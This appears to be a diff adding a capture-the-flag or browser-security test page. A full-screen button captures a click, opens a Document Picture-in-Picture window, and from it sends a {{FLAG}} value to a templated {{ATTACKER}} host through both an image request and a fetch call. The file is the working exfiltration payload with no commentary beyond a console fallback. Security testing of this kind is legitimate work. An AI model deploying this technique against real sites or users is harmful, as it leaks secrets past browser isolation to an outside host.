@@ -1,0 +1,12 @@
+<button id="launch" style="position:fixed;inset:0;width:100%;height:100%">Open document picture in picture</button>
+<script>
+document.getElementById('launch').addEventListener('click', async () => {
+  try {
+    const child = await documentPictureInPicture.requestWindow();
+    child.document.body.innerHTML = '<img src="{{ATTACKER}}/pip?flag={{FLAG}}">';
+    child.fetch('{{ATTACKER}}/pip-fetch?flag={{FLAG}}').catch(() => {});
+  } catch (error) {
+    console.log('document picture in picture unavailable:', error.name);
+  }
+});
+</script>
